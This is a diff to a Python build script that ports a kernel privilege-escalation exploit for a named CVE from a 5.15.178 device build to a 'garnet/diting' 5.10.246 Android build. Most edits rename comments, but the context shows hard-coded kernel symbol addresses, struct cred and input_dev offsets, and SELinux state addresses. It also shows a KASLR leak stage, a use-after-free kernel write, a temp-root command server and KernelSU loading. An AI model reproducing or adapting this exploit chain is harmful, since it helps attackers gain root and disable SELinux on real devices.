@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Create the diting 5.10.246 source set from the pristine 5.15 reference.
+"""Create the garnet-diting 5.10.246 source set from the pristine 5.15 reference.
 
 Reads ../upstream/CVE-2026-99491 (never modified) and writes patched copies to
 tool/src.  Every substitution is asserted so a changed upstream file fails
@@ -23,7 +23,7 @@ FILES = [
 ]
 
 REPL = [
-    # --- kernel symbols (diting vmlinux .symtab) ---
+    # --- kernel symbols (garnet vmlinux .symtab) ---
     ("#define SYM_UHID_WORKER     0xffffffc009762578ULL /* add_worker.cfi_jt */",
      "#define SYM_UHID_WORKER     0xffffffc00983eaf8ULL /* add_worker.cfi_jt */"),
     ("#define SYM_EVDEV_EVENTS    0xffffffc008f25450ULL /* evdev_events */",
@@ -34,28 +34,28 @@ REPL = [
      "#define SYM_SELINUX_BLOB_SIZES 0xffffffc00a2fac40ULL /* selinux_blob_sizes */"),
     ("#define SYM_SELINUX_STATE   0xffffffc00ad99cf0ULL /* enforcing@0, checkreqprot@1,\n                                                   * initialized@2, policycap@3 */",
      "#define SYM_SELINUX_STATE   0xffffffc00aa53b90ULL /* enforcing@0, checkreqprot@1,\n                                                   * initialized@2, policycap@3 */"),
-    # --- input_dev tail (diting: h_list 0x5c0, num/max/vals 0x5e0/0x5e4/0x5e8) ---
+    # --- input_dev tail (garnet 5.10.246: h_list 0x5c0, num/max/vals 0x5e0/0x5e4/0x5e8) ---
     ("#define DEV_H_LIST       1488", "#define DEV_H_LIST       1472"),
     ("#define DEV_NUM_VALS     1520", "#define DEV_NUM_VALS     1504"),
     ("#define DEV_MAX_VALS     1524", "#define DEV_MAX_VALS     1508"),
     ("#define DEV_VALS         1528", "#define DEV_VALS         1512"),
-    # --- cred trace selectors (diting) ---
+    # --- cred trace selectors (garnet) ---
     (" *    (bytes_req 0xb0, prepare_creds call-site low21 0x18a128) and the",
      " *    (bytes_req 0xa8, prepare_creds call-site low21 0x18585c) and the"),
     (" * Offsets are for the 5.15.178 device build (vmlinux .symtab +",
-     " * Offsets are for the diting 5.10.246 device build (vmlinux .symtab +"),
+     " * Offsets are for the garnet 5.10.246 device build (vmlinux .symtab +"),
     ("#define CRED_REQ 0xb0ULL        /* sizeof(struct cred) */",
      "#define CRED_REQ 0xa8ULL        /* sizeof(struct cred) */"),
     ("#define CRED_SITE_LOW21 0x18a128UL /* prepare_creds -> cred_jar alloc */",
      "#define CRED_SITE_LOW21 0x18585cUL /* prepare_creds -> cred_jar alloc */"),
     ("#define BLOB_SITE_LOW21 0xa4af8UL  /* lsm_cred_alloc -> kzalloc(blob) */",
      "#define BLOB_SITE_LOW21 0xbc868UL  /* security_prepare_creds -> __kmalloc(blob) */"),
-    # --- AVC node allocation site (diting) ---
+    # --- AVC node allocation site (garnet) ---
     ("#define AVC_SITE_LOW21 0xaca00UL", "#define AVC_SITE_LOW21 0xc44e0UL"),
 ]
 
 ROOTSERVER_CODE = r'''
-/* --- diting temp-root command server -------------------------------- */
+/* --- garnet/diting temp-root command server ------------------------- */
 #include <stdarg.h>
 #include <sys/prctl.h>
 #include <sys/syscall.h>
@@ -508,7 +508,7 @@ static int rootserver_main(void) {
 '''
 
 LEAK_CMD = r'''
-    /* diting: leak-only stage (validates the ToolSerial OOB + evdev read
+    /* garnet/diting: leak-only stage (validates the ToolSerial OOB + evdev read
      * before any kernel write). */
     if (argc > 1 && !strcmp(argv[1], "rootserver"))
         return rootserver_main();
@@ -564,7 +564,7 @@ LEAK_CMD = r'''
                     (worker & 0xfff) == (SYM_UHID_WORKER & 0xfff)) ? 0 : 1;
         }
     }
-    /* diting: tracefs trigger smoke test. */
+    /* garnet/diting: tracefs trigger smoke test. */
     if (argc > 1 && !strcmp(argv[1], "trace")) {
         int rc = trace_prepare();
 
@@ -1590,7 +1590,7 @@ static int direct_uaf_write_ex("""
         die("ksu_child_stage call not found")
     text = text.replace(kchild, "#ifndef NO_KSU\n" + kchild + "#endif\n")
 
-    # diting KSU symbol table / module defaults (REPORT section 6.3).
+    # shared garnet-diting KSU symbol table / module defaults (REPORT section 6.3).
     syms_old = '"/data/local/tmp/ko-syms-5.15.178.txt"'
     syms_new = '"/data/local/tmp/ko-syms-5.10.246-garnet-diting.txt"'
     if text.count(syms_old) != 2:
@@ -3150,7 +3150,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
     if text.count(_old) == 1:
         text = text.replace(_old, _new)
 
-    # --- timing / affinity hardening (diting 5.10.246 profile) ----------
+    # --- timing / affinity hardening (garnet 5.10.246 profile) ----------
     # Mirrors sesame's verified-pin read-back + fallback and its short
     # event-driven timing (1 ms guards, 1 ms polls) instead of long blind
     # sleeps.  All timing anchors below are in the already-patched text.
@@ -3159,7 +3159,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
     _timing_edits.append((
         "profile constants comment",
         r"""#define CRED_REQ 0xa8ULL        /* sizeof(struct cred) */""",
-        r"""/* diting 5.10.246 release (5.10.246-android12-9-00021-gc9ff65e4f0d7-
+        r"""/* garnet 5.10.246 release (5.10.246-android12-9-00021-gc9ff65e4f0d7-
  * ab15866348): sizeof(struct cred) = 168 (0xa8), cred->security at +120
  * (0x78).  The profile's trace.gfp (offset 20, size 4) is for page-alloc
  * tracing; this cred/blob trace path does not use it. */
@@ -3567,7 +3567,7 @@ static int pin_cpu_preferred(int pref, const cpu_set_t *allowed,
     pinned = 0;
     usleep(150000);
     rc = 0;""",
-        r"""    /* diting 5.10.246 uhid_char_write calls hid_input_report()
+        r"""    /* garnet 5.10.246 uhid_char_write calls hid_input_report()
      * synchronously (vmlinux disassembly), so the vals[] store has landed
      * before write() returns.  Keep one short sesame-style guard instead
      * of the old fixed 150 ms sleep before teardown. */
@@ -4461,7 +4461,7 @@ static int avc_filter_raw_nodes(const unsigned long long *raw, int nraw,
             goto out;
         g_uaf_trigger_ts_ms = now_ms();
     }
-    /* diting 5.10.246 uhid_char_write calls hid_input_report()
+    /* garnet 5.10.246 uhid_char_write calls hid_input_report()
      * synchronously (vmlinux disassembly), so the vals[] store has landed
      * before write() returns.  Keep one short sesame-style guard instead
      * of the old fixed 150 ms sleep before teardown. */
@@ -4828,7 +4828,7 @@ b_report:
 
     open(path, "w").write(text)
 
-    # --- ksu_boot.c: diting defaults + pre-extracted libksud.so ----------
+    # --- ksu_boot.c: garnet/diting defaults + pre-extracted libksud.so ---
     kp = os.path.join(DST, "ksu_boot.c")
     k = open(kp).read()
     kold = '#define KSU_SYMS_DEFAULT "/data/local/tmp/ko-syms-5.15.178.txt"'
@@ -6186,7 +6186,7 @@ static int kaslr_leak_checked(unsigned long long *worker_out,
 '''        int lcpu = 0;
 ''', "leak mode vars")
     _old_loop_start = "        for (int a = 0; a < 4 && !lok; a++) {"
-    _old_loop_end = "    }\n    /* diting: tracefs trigger smoke test. */"
+    _old_loop_end = "    }\n    /* garnet/diting: tracefs trigger smoke test. */"
     _new_loop = '''        unsigned long long worker = 0, slide = 0;
 
         if (kaslr_leak_checked(&worker, &slide, "leak") != 0)
